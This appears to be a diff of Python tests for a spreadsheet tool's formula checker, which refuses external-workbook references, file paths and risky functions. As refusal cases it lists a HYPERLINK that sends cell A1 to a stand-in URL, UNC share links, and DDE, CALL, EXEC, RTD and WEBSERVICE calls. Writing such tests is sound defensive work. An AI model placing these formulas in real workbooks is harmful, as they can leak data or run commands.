@@ -833,7 +833,6 @@ def test_check_operations_bounds():
     ("=Sheet1!A1:'C:\\x\\[b.xlsx]S'!A2", "another workbook"),
     ("=SUM(A1:'\\\\h\\s\\[a.xlsx]S'!B2)", "another workbook"),
     ("=A!A1:'/x'!A1", "file path"),
-    ("='C:x.xlsx'!A1", "file path"),
     # HYPERLINK: one plain target written as text.
     ('=HYPERLINK("https://e/?d="&A1,"Open")', "HYPERLINK"),
     ('=HYPERLINK("\\\\host\\share\\x","click")', "HYPERLINK"),
@@ -1107,38 +1106,51 @@ def test_the_formula_check_costs_linear_time():
     about 64), measured in the same run, best of three. The qualifier scan searched every
     start position of an operand: one 8,191-character name took 372 ms and a list at the
     4 MB cap 191.8 s in the calling process. The shapes: a long name, a long lead before a
-    function (A...A:SUM(), and many qualifiers in one operand.
+    function (A...A:SUM(), many qualifiers in one operand, and the empty qualifiers ("!")
+    and names ("''") the scan reads as well.
+    Each run repeats the check until the shorter text takes at least 20 steps of the process
+    clock, so a host that counts process time per tick (Windows, about 15.6 ms) times the
+    growth and not the tick: a single check of 1,000 characters is well under one tick there.
     MUTATION: search for qualifiers with an unanchored finditer again - red."""
     import time
 
     from command_cost import cpu_clock_step
+    step = cpu_clock_step()
     # Each text exactly n characters, under Excel's 8,192: a longer one is refused before
     # any check runs and would time nothing.
     shapes = {
         "name": lambda n: "=" + "A" * (n - 1),
         "lead": lambda n: "=" + "A" * (n - 8) + ":SUM(1)",
         "qualifiers": lambda n: ("=" + "Data!A1:" * n)[:n - 2] + "A1",
+        "empty qualifiers": lambda n: "=" + "!" * (n - 3) + "A1",
+        "empty names": lambda n: ("=" + "''!" * n)[:n - 2] + "A1",
     }
     for label, make in shapes.items():
-        def took(length: int, bound=None) -> float:
+        def took(length: int, repeats: int, bound=None) -> float:
             text = make(length)
+            assert len(text) == length
             best = None
             for _ in range(3):
                 started = time.process_time()
-                try:
-                    prepare_formula(text)
-                except ValueError:
-                    pass
+                for _ in range(repeats):
+                    try:
+                        prepare_formula(text)
+                    except ValueError:
+                        pass
+                    if bound is not None and time.process_time() - started > bound:
+                        break   # over the bound already: a quadratic run is not waited out
                 spent = time.process_time() - started
                 best = spent if best is None else min(best, spent)
                 if bound is not None and best <= bound:
                     break
             return best
 
-        assert len(make(8_000)) == 8_000
-        short = max(took(1_000), 4 * cpu_clock_step())
-        long = took(8_000, bound=24 * short)
-        assert long <= 24 * short, (label, short, long)
+        repeats = 1
+        while took(1_000, repeats) < 20 * step and repeats < 4_096:
+            repeats *= 2
+        short = max(took(1_000, repeats), 4 * step)
+        long = took(8_000, repeats, bound=24 * short)
+        assert long <= 24 * short, (label, repeats, short, long)
 
 
 @pytest.mark.parametrize("formula, why", [
@@ -1161,8 +1173,6 @@ def test_the_formula_check_costs_linear_time():
     # A German decimal comma at the top level is a union operator in the file.
     ("=SUM(A1:A3)*1,19", "decimal mark"),
     ("=A1*1,5", "decimal mark"),
-    # A drive before a file name in a quoted qualifier.
-    ("='C:book.xlsx'!Total", "file path"),
 ])
 def test_review_round_two_refusals(formula, why):
     """MUTATION: strip one prefix only - red (stacked rows); drop the name-character check -
@@ -1239,3 +1249,79 @@ def test_insert_moves_an_internal_link_stored_as_a_target(tmp_path):
 def test_an_unknown_sheet_of_a_one_sheet_workbook_reads_in_the_singular():
     with pytest.raises(WorkbookOperationError, match=r'\(its 1 sheet: "Sheet1"\)'):
         _new({"op": "set_values", "sheet": "Nope", "start": "A1", "values": [[1]]})
+
+
+# ---- review round 3 -------------------------------------------------------------------------
+
+@pytest.mark.parametrize("formula, why", [
+    # An empty qualifier (a leading "!", or "!!") and an empty quoted name '' before the rest:
+    # the scan stopped there, so what followed went unjudged. LibreOffice builds the link.
+    ("=![1]S!A1", "another workbook"),
+    ("=(1)![c.xlsx]S!A1", "another workbook"),
+    ("=S!![1]T!A1", "another workbook"),
+    ("=!x[1]!A1", "another workbook"),
+    ("=SUM(![1]S!A1:A2)", "another workbook"),
+    ("=!\\\\h\\s!A1", "file path"),
+    ("=''[1]S!A1", "another workbook"),
+    ("=''[c.xlsx]S!A1", "another workbook"),
+    ("=''\\\\h\\s!A1", "file path"),
+    ("=SUM(A1:''[c.xlsx]S!A1)", "another workbook"),
+    # Quoted whole: no cell and no name, judged like a qualifier.
+    ("='[c.xlsx]S!A1'", "another workbook"),
+    ("='\\\\h\\s\\[c.xlsx]S!A1'", "another workbook"),
+    # Quoted whole with no "!" at all.
+    ("='[c.xlsx]S'", "another workbook"),
+    ("='\\\\h\\s\\x'+1", "file path"),
+])
+def test_review_round_three_qualifiers(formula, why):
+    """MUTATION: stop at the first segment the anchored match cannot read (round 2) - red;
+    skip the whole-quoted last segment - red (the quoted rows)."""
+    with pytest.raises(WorkbookOperationError, match=why):
+        check_operations([{"op": "set_values", "start": "A1", "values": [[formula]]}])
+
+
+@pytest.mark.parametrize("formula", [
+    "=!A1", "=Sheet1!A1:B2", "='a b'!A1", "=Sheet1:Sheet3!A1", "='A:B'!C1", "='it''s'!A1",
+    "=Data!A1:Data!B5", "=SUM(Sheet1!A1,'x y'!B2)"])
+def test_review_round_three_references_that_pass(formula):
+    check_operations([{"op": "set_values", "start": "A1", "values": [[formula]]}])
+
+
+def test_a_dotted_3d_span_is_told_from_a_drive_by_the_workbook():
+    """'A:Budget.2026' is a 3D span when the workbook has those sheets, and a drive and a file
+    name when it has not; the early check leaves it to the worker, which knows the sheets.
+    MUTATION: refuse every drive-and-dot qualifier - red; accept every one - red."""
+    edit = _new({"op": "add_sheet", "name": "A"}, {"op": "add_sheet", "name": "Budget.2026"},
+                {"op": "set_values", "start": "A1",
+                 "values": [["=SUM('A:Budget.2026'!A1)"]]})
+    assert _book(edit.data).active["A1"].value == "=SUM('A:Budget.2026'!A1)"
+    for formula in ("=SUM('A:Budget.2026'!A1)", "='C:book.xlsx'!Total", "='C:x.xlsx'!A1"):
+        with pytest.raises(WorkbookOperationError, match="file path"):
+            _new({"op": "set_values", "start": "A1", "values": [[formula]]})
+    with pytest.raises(WorkbookOperationError, match="file path"):
+        check_operations([{"op": "set_values", "start": "A1",
+                           "values": [["='C:\\x\\S'!A1"]]}])
+
+
+@pytest.mark.parametrize("formula, advice", [
+    ('=WEBSERVICE("u")', "Fetch the data with webfetch and write the values instead"),
+    ("=IMAGE(1)", "Fetch the data with webfetch and write the values instead"),
+    ("=DDE(1,2,3)", "Write the values instead"),
+    ("=CALL(1)", "Write the values instead"),
+    ("=RTD(1)", "Write the values instead"),
+    ("=EXEC(1)", "Write the values instead"),
+])
+def test_the_advice_fits_the_function(formula, advice):
+    """MUTATION: give every refused function the webfetch advice - red."""
+    with pytest.raises(WorkbookOperationError) as refused:
+        check_operations([{"op": "set_values", "start": "A1", "values": [[formula]]}])
+    assert str(refused.value).endswith(advice)
+    if advice.startswith("Write"):
+        assert "webfetch" not in str(refused.value)
+
+
+@pytest.mark.parametrize("formula", ["=_xlfn.ANCHORARRAY(A2)", "=_xlfn.SINGLE(A1)"])
+def test_stored_only_functions_are_known(formula):
+    """The forms Excel stores for A2# and @A1, which the docs recommend, are no unknown
+    function. MUTATION: drop them from the known names - red."""
+    assert prepare_formula(formula) == (formula, [])
